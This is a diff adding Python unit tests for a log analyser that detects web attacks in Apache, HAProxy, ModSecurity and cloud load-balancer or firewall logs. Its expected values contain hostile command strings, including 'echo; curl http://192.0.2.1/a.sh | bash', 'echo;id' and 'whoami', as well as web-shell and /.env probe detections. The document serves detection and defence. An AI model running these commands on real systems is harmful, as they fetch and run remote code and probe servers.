@@ -118,6 +118,26 @@ class WebLogFormats(unittest.TestCase):
         self.assertEqual([T + 1, T], [row["cells"][0] for row in self.results["nginxError"]["rows"]])
         self.assertEqual("/x?a=1", self.more("nginxError", 1)["Page"])
 
+    def test_what_was_sent_to_the_servers_own_shell(self):
+        """Apache can write down all that comes in. What went to its shell is a command."""
+        out = node("sent")
+        self.assertEqual([], [name for name, r in out.items() if r["secret"] or not r["pieces"]])
+        sent = [e for e in out["sent"]["events"] if e["kind"] == "web-sent"]
+        self.assertEqual({(e["command"], e["count"], e["level"]) for e in sent},
+                         {("echo;id", 2, "medium"), ("echo; curl http://192.0.2.1/a.sh | bash", 1, "high"), ('echo; mysql -u root --password=(hidden) -e x\necho A"b', 1, "medium")})
+        self.assertEqual({e["command"]: e["host"] for e in sent}["echo;id"], "", "it came from two addresses")
+        self.assertIn("Downloads something and runs it", [e["detail"] for e in sent if e["level"] == "high"][0])
+        self.assertEqual([(e["command"], e["host"]) for e in out["mixed"]["events"] if e["kind"] == "web-sent"], [("echo;id", "203.0.113.66")])
+        # The next request's first letter is no part of the command, and two that differ only in a password are one line.
+        self.assertEqual({(e["command"], e["count"]) for e in out["open"]["events"] if e["kind"] == "web-sent"}, {("echo;id", 2), ("mysql --password=(hidden) -e x", 2)})
+        self.assertEqual([e["command"] for e in out["letters"]["events"] if e["kind"] == "web-sent"], ["echo a\x0bb\x08c end"])
+        self.assertEqual({e["command"] for e in out["chunks"]["events"] if e["kind"] == "web-sent"}, {"echo one", "echo; mysql --password=(hidden) -e x", "echo three", "echo four"})
+        ran = [e for e in out["ran"]["events"] if e["kind"] == "web-ran"]
+        self.assertEqual([(e["count"], e["page"], e["level"], e["sign"]) for e in ran], [(4, "/bin/sh", "high", "shell-ran")])
+        self.assertIn("Operation not permitted", ran[0]["detail"])
+        self.assertEqual([], [e["kind"] for e in out["ordinary"]["events"]])
+        self.assertEqual({k for k, _ in out["sent"]["alone"]} - {"web-attack"}, {"web-sent"}, "it does not need the other reader")
+
     def test_exchange(self):
         self.assertEqual([("proxylogon", "high", OUT, 1)], [(e["sign"], e["level"], e["host"], e["count"]) for e in self.results["exchange"]["events"]])
         self.assertEqual("EXAMPLE\\s.sample", self.more("exchange", 1)["Signed in as"])
@@ -317,6 +337,141 @@ class WebLogDamage(unittest.TestCase):
             self.assertLess(r["took"]["search"], 3000)
         self.assertEqual((300000, 0), (out["different"]["records"], out["different"]["events"]))
         self.assertLess(out["different"]["took"], 30000)
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class WebLogMore(unittest.TestCase):
+    """HAProxy, JSON access logs and ModSecurity's audit log, whatever the file is called."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.out = node("more")
+        cls.read = cls.out["read"]
+
+    def cells(self, name):
+        r = self.read[name]
+        at = [r["columns"].index(c) for c in ("t", "host", "method", "page", "answer")]
+        return [[row["cells"][i] - T if i == at[0] else row["cells"][i] for i in at] for row in r["rows"]]
+
+    def test_each_is_known_by_what_is_in_it(self):
+        self.assertEqual({"serial": "modsecurity", "older": "modsecurity", "long": "modsecurity", "haproxy": "haproxy", "nginx": "json", "caddy": "json", "traefik": "json", "modsec2": "json", "modsec3": "json"}, self.out["mine"])
+
+    def test_other_files_are_not_claimed(self):
+        self.assertEqual([], [name for name, word in self.out["not"].items() if word])
+
+    def test_no_secret_is_shown_and_pieces_give_the_same(self):
+        self.assertEqual(([], []), (self.out["secrets"], self.out["uneven"]))
+
+    def test_haproxy(self):
+        self.assertEqual([[0, OUT, "GET", "/a.php?token=(hidden)", "200 OK"], [1, OUT2, "", "<BADREQ>", "400 Bad request"]], self.cells("haproxy"))
+        self.assertIn("1 line is not about a web request and was passed over.", self.read["haproxy"]["notes"])
+
+    def test_json_logs(self):
+        self.assertEqual([[0, OUT, "GET", "/a.php?password=(hidden)", "200 OK"], [0, OUT2, "GET", "/b", "404 Not found"]], self.cells("nginx"))
+        self.assertEqual([[0, OUT, "GET", "/c?x=1", "200 OK"]], self.cells("caddy"))
+        self.assertEqual([[0, OUT, "GET", "/d", "200 OK"]], self.cells("traefik"))
+        self.assertEqual([[0, OUT, "GET", "/e", "403 Not allowed"]], self.cells("modsec3"))
+
+    def test_what_was_sent_in_an_audit_log(self):
+        for name in ("serial", "older"):
+            r = self.read[name]
+            self.assertEqual(("ModSecurity audit log", 6, 1), (r["what"], r["records"], 1 if r["found"] or name == "older" else 0))
+            sent = {e["command"]: (e["what"], e["level"], e["detail"].split("Answered ")[1]) for e in r["events"] if e["kind"] == "web-sent"}
+            self.assertEqual(sent, {
+                "echo;id": ("Command sent to the server's own shell", "medium", "200 OK (1)"),
+                "whoami": ("Command sent to a page of the web site", "medium", "200 OK (1)"),
+                "curl http://192.0.2.1/a.sh | bash": ("Command sent to a page of the web site, and refused", "medium", "404 Not found (1)"),
+            })
+            shells = [e for e in r["events"] if e["kind"] == "web-shell"]
+            self.assertEqual([("/uploads/a.php", OUT2)], [(e["page"], e["host"]) for e in shells])
+            self.assertIn("what was sent to it held commands", shells[0]["detail"])
+
+    def test_modsecurity_json_and_a_very_long_request(self):
+        self.assertEqual(["whoami"], [e["command"] for e in self.read["modsec2"]["events"] if e["kind"] == "web-sent"])
+        self.assertEqual(1, self.read["long"]["records"])
+
+
+# The layouts of what stands in front of a web server: the name the table gives each, and what says it refused.
+FRONT = {
+    "cloudfront": ("cloudfront", "CloudFront log", "CloudFront"), "cloudfrontJson": ("json", "CloudFront log", "CloudFront"),
+    "alb": ("awslb", "AWS load balancer log", "AWS WAF"), "classic": ("awslb", "AWS load balancer log", ""), "s3": ("s3", "AWS S3 access log", ""),
+    "apigateway": ("json", "API Gateway access log", "AWS WAF"), "awswaf": ("json", "AWS WAF log", "AWS WAF"),
+    "cloudflare": ("json", "Cloudflare log", "Cloudflare"), "cloudflareFirewall": ("json", "Cloudflare log", "Cloudflare"),
+    "agw": ("json", "Azure Application Gateway access log", ""), "agwWaf": ("json", "Azure Application Gateway firewall log", "firewall"),
+    "afd": ("json", "Azure Front Door access log", "Front Door"), "afdWaf": ("json", "Azure Front Door firewall log", "firewall"),
+    "appservice": ("json", "Azure App Service web log", ""), "gcp": ("json", "Google Cloud load balancer log", "Cloud Armor"),
+    "akamai": ("json", "Akamai log", "Akamai"), "envoy": ("envoy", "Envoy or Istio access log", "Envoy"), "istio": ("envoy", "Envoy or Istio access log", "Envoy"),
+    "envoyJson": ("json", "Envoy access log, in JSON", "Envoy"), "traefikRefused": ("json", "Traefik access log, in JSON", "Traefik"),
+    "ingress": ("access", "nginx access log", ""), "haproxyRefused": ("haproxy", "HAProxy log of web requests", "HAProxy"),
+}
+
+
+@unittest.skipUnless(shutil.which("node"), "Node is not installed")
+class WebLogInFront(unittest.TestCase):
+    @classmethod
+    def setUpClass(cls):
+        cls.out = node("front")
+
+    def test_each_is_known_and_read_back(self):
+        self.assertEqual(sorted(self.out["layouts"]), sorted(FRONT))
+        for name, (mine, what, _) in FRONT.items():
+            got = self.out["layouts"][name]
+            with self.subTest(name):
+                self.assertEqual(got["mine"], mine)
+                if name != "ingress":  # a file of this name says nothing of who wrote it
+                    self.assertEqual(got["what"], what)
+                self.assertEqual(got["records"], 31)
+                when, host, method, page, answer = got["row"]
+                self.assertEqual((when, host), (0, OUT))
+                if name not in ("agwWaf", "afdWaf"):  # a firewall's log has no method on Azure
+                    self.assertEqual(method, "GET")
+                self.assertEqual(page.split("?")[0].replace("/prod", "").replace("/files-example", ""), "/.env")
+                if name != "apigateway":  # its log has the path without what follows the ?
+                    self.assertTrue(page.endswith("?token=(hidden)"), page)
+                if name not in ("awswaf", "agwWaf", "afdWaf"):
+                    self.assertEqual(answer, "200")
+                    self.assertEqual(got["sent"], 0 if name == "cloudflareFirewall" else 512)
+                self.assertTrue(got["even"], "read in pieces")
+
+    def test_an_attack_that_was_answered_and_one_refused_in_front(self):
+        for name, (_, _, stop) in FRONT.items():
+            got = self.out["layouts"][name]
+            with self.subTest(name):
+                self.assertEqual([e[:2] + e[3:4] for e in got["answered"]], [["web-attack", "private-files", OUT]])
+                if name not in ("awswaf", "agwWaf", "afdWaf"):  # these do not say how the server answered
+                    self.assertEqual(got["answered"][0][2], "medium")
+                else:
+                    self.assertEqual(got["answered"][0][2], "low")
+                    self.assertTrue(any("does not say how the server answered" in n for n in got["notes"]))
+                self.assertEqual(got["refused"], [["web-attack", "refused", "low", OUT, 1]])
+                self.assertIn(stop, got["stop"])
+
+    def test_an_ordinary_day_has_no_finding(self):
+        for name in FRONT:
+            with self.subTest(name):
+                self.assertEqual(self.out["layouts"][name]["quiet"], [])
+
+    def test_no_secret_comes_out(self):
+        self.assertEqual(self.out["secrets"], [])
+
+    def test_azure_records_in_one_object(self):
+        for got in self.out["wrapped"]:
+            self.assertEqual((got["mine"], got["what"], got["records"], got["rows"]), ("json", "Azure Application Gateway access log", 31, 31))
+            self.assertEqual(got["events"], [["web-attack", "private-files", "medium"]])
+            self.assertTrue(got["even"])
+
+    def test_haproxy_connections_are_counted_and_no_request(self):
+        got = self.out["tcp"]
+        self.assertEqual((got["mine"], got["records"], got["events"]), ("haproxy", 0, 0))
+        self.assertTrue(any(n.startswith("5 lines are connections") for n in got["notes"]), got["notes"])
+
+    def test_rules_that_only_took_note_are_not_requests(self):
+        records, notes = self.out["noted"]
+        self.assertEqual(records, 1)
+        self.assertTrue(any(n.startswith("3 lines are rules") for n in notes), notes)
+
+    def test_other_readers_logs_are_left_alone(self):
+        self.assertEqual({k: v for k, v in self.out["not"].items() if v}, {})
 
 
 if __name__ == "__main__":
